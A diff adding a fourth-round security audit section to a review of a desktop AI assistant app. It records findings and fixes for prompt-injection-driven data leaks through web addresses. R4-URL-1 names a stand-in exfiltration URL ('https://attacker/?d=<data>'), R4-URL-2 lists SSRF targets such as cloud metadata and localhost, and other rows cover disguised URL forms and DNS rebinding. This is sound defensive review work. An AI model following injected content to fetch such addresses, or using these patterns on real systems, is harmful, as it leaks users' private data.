@@ -359,3 +359,75 @@ To check by hand in the running app: the three new native dialogs (approvals loo
 added, connector policy loosened), also while the cockpit is in front; a real emergency stop on a hung
 engine; the first-screenshot question on a cloud brain; Local-only closing the account connection;
 the phone list after enrol and revoke.
+
+## 9. Round 4, 30 December 2026 (branch `production-readiness-r4`)
+
+Round 4 closed the four Medium items left open by round 3 as far as they can be closed, and looked
+again at what its own fixes left. Every row names its evidence, the fix and how it was verified.
+"Tests" means automated tests that run the real code with stand-ins for the model, the dialogs and
+the network; what was seen in the running application is in ROUND_4_FINAL_VALIDATION.md, section 3,
+and nowhere else.
+
+### 9.1 Web addresses after outside content
+
+| Id | Severity | Evidence | Impact | Remediation | Verification | Status |
+|---|---|---|---|---|---|---|
+| R4-URL-1 | Medium | The outside-content gate had no rule for any tool that takes an address (`agent.py`, `_approval`) | After a page, a mail or a connector result, the model could fetch or open `https://attacker/?d=<data>` with no question, in both approvals modes | `jarvis_voice/url_gate.py`: an address that neither the user nor a tool result gave is asked about, naming the host only; a yes makes it known | `tests/test_url_gate_brain.py` (28 sub-cases failed before) | Fixed, limits in 9.2 |
+| R4-URL-2 | Medium | The model's own `WebFetch` had no address check: `127.0.0.1`, `localhost:11434`, `169.254.169.254`, LAN and `[::1]` passed | The fetch could read the engine's own port, local services and cloud metadata | Refused by form, and by look-up for a name that points there; a host the user wrote is allowed | `tests/test_url_gate_brain.py` (44 of 48 sub-cases failed before) | Fixed; rebinding open (R4-URL-10) |
+| R4-URL-3 | Medium | No shape check for `WebFetch`, `browse_open`, `chrome_open`, `play_media`, `watch_page` | Credentials in the address, `good\@evil`, hidden and direction characters, hex/octal/dword hosts reached the tools | One reading (`url_gate.check`) for every address field | same tests | Fixed |
+| R4-URL-4 | Low | `lean.open_target` accepted anything matching `https?://\S+` | Disguised addresses handed to `os.startfile` / `xdg-open` | Validator in both paths | `LeanOpen` tests (9 failed before) | Fixed |
+| R4-URL-5 | Low | `tasks/guard.public_url` accepted 9 of 10 disguised forms | A background task's fetch took them | Shape check first | `BackgroundTasks` tests | Fixed |
+| R4-URL-6 | Low | Nine places in the app each had their own inline check before `shell.openExternal`; none refused credentials | `https://good@evil/` went to the system browser | `electron/services/outside-url.js`, used by every place; the parsed address is handed on, never the given text | `tests/node/r4-outside-url.test.js` (9 raw call sites before, 0 after) | Fixed |
+| R4-URL-7 | Low | Chrome control checked the parsed address and sent the raw text; another port counted as the allowed site | Two readers of one text | Canonical address checked and sent; usual port only | 2 tests failed before | Fixed |
+| R4-URL-8 | Low | The built-in browsers took disguised forms that `new URL` normalised silently | The page opened was not the one the text showed | Shape check before the browser rules | 1 test failed before | Fixed |
+| R4-URL-9 | Info | Read-only connector tools were not asked about after outside content | A `fetch(url)` connector tool was an unasked channel | Covered by R4-URL-1 | sub-case in the same tests | Fixed |
+| R4-URL-10 | Medium | A name the gate could not look up, or not within 3 s, was let through; the bundled CLI (2.1.318) resolves the name again itself with no pinning | A slow or failed look-up was unjudged; a name with a zero lifetime can answer public to the gate and local to the fetch (DNS rebinding) | A name with no answer in time is refused (left to the proxy only when the engine is configured with one) | `tests/test_r4_url_followup.py` | **Partly fixed.** The check-to-use gap is open: it needs an engine-owned fetch tool or a pinning proxy, a design change. Limits: after outside content the address is asked about; the fetched text reaches only the model |
+| R4-URL-11 | Medium-low | Search queries passed the outbound guard's detectors but nothing judged long or encoded text after outside content | Data could ride a search query to the search provider | `outbound.query_payload`: after outside content a query over 240 characters, with a long hex or mixed run, encoded bytes or an address with data is asked about, in Full Trust too | same file; 14 ordinary queries in three languages × 4 tools × 2 modes ask nothing | Fixed; short plain-text private data in a query has no shape and is not asked about |
+| R4-URL-12 | Medium | A link the model wrote opened after a shape check; the destination was not shown | A click could carry data, or go to another site than the text names | Every such link shows its real host (ASCII) on hover; the app asks in its own native dialog when the text names another site, the host is a look-alike (`xn--`), or more than 200 characters follow `?`/`#`; anything but a yes leaves it shut | `tests/node/r4-written-link.test.js`; 15 ordinary link shapes open with no question | Fixed; a short carried value to a host the text does not contradict opens on one click |
+| R4-URL-13 | Medium | `workspace_open_panel` with an address was outside the new reading (found by the integration review) | Same as R4-URL-1 through that tool | Added to the gate; the app side uses the shared validator | `tests/node/workspace-engine-bridge.test.js` (1 failed before) | Fixed |
+| R4-URL-14 | Low | A resumed conversation got its outside-content mark back but not its known addresses | Every address asked again | Known addresses are rebuilt from the saved tool calls; the user's own earlier lines are not trusted from the notebook | same engine test file | Partly fixed, by design |
+| R4-URL-15 | Medium | Review only. A Start-menu shortcut's arguments are never judged (`apps.py`, `shortcut_refusal` reads the target only); only the Startup folder is write-guarded | A planted shortcut runs with its arguments when the model launches the app by name | None yet: refusing shortcuts with arguments breaks ordinary ones | — | **Open, owner decision** (ask on arguments, or write-guard the Programs folder) |
+| R4-URL-16 | Medium-low | Review only. A remote connector may be saved with a private or link-local https address; nothing checks where its name resolves. Redirects are safe (`mcp/http.js` refuses every 3xx) | A user-added connector can point at the LAN | None yet: refusing LAN servers changes what the user can do | — | **Open** |
+
+Image auto-load was checked and needs no fix: no page builds a picture element from a model-written
+address (chat, info panel, the cockpit chat); this is now pinned by a test.
+
+### 9.2 What the address gate does not cover
+
+Choosing among addresses a page listed (a low-bandwidth channel); an address fetched exactly as a
+page showed it; short private text in a search query; a link with a short carried value; DNS
+rebinding for the model's own fetch (R4-URL-10); an unattended schedule that meets the new question
+waits for a yes that may not come.
+
+### 9.3 Stored data
+
+| Id | Severity | Evidence | Impact | Remediation | Verification | Status |
+|---|---|---|---|---|---|---|
+| R4-DATA-1 | Low | `phone-cert.json` held the phone link's certificate and its private key in the clear (`electron/services/phone-server.js`); both file guards already refused the assistant's tools access to it | Another program of the same user could read the key and pose as this PC to the paired phone on the local network | The key is kept by the OS secure store (`phone-key.json`, through `key-store.js`); the certificate file holds only public parts. An existing file keeps its certificate and key: the same key is moved, then taken out of the file. Both guards name the new file | `tests/node/r4-phone-key.test.js` (4 of 5 failed before) | Fixed. Where the system has no secure store the file stays as it was, owner-only. The owner's test profile was not touched; its file moves the first time the phone link starts there |
+
+### 9.4 Stop, tool history and what a reply may claim
+
+These were the agent-quality Mediums R3-AI-6, 7 and 8. Details and limits are in
+FINAL_PRODUCTION_READINESS_REPORT.md; the security-relevant part:
+
+- **Stop (R3-AI-8).** Stop now tells the main process, which answers the stopped turn's open
+  questions with no and refuses its calls that have not started; the engine refuses new calls of a
+  stopped turn; a typed line stopped before the engine began it is refused when it arrives. A real
+  experiment with the engine's SDK and bundled CLI (no app) showed a foreground shell command is
+  ended by the stop and a background one is not; an explicit Stop now ends the turn's background
+  jobs too. The chat no longer says "stopped" for something still running: a row reads stopped,
+  handed to the app (which finishes it), no answer came back, or its real result. Not cancellable
+  and said so: an app action already running in main, the provider side of a non-agent model's
+  answer, detached children of a shell command (not proven either way).
+- **Tool history (R3-AI-7).** Every run of a tool keeps its own row in the chat and its own record
+  in the engine's run log (start time, duration, status; no arguments, no result text), kept for
+  the last 50 runs across restarts.
+- **Claims (R3-AI-6).** What a reply may claim is decided by the turn's record of acting tools,
+  not by a word list. Not detectable: a claim about a different action than the one that succeeded.
+
+### 9.5 Count and open list after round 4
+
+Round 4: 17 findings recorded (R4-URL-1 to 16, R4-DATA-1): 13 fixed, 2 partly fixed (R4-URL-10,
+R4-URL-14), 2 open after review only (R4-URL-15, R4-URL-16). No Critical and no High was found.
+Open Medium after round 4: R4-URL-10 (rebinding gap), R4-URL-15 (shortcut arguments), SEC-26, and
+SEC-03's last part. Owner only: SEC-40 (signing and updates).
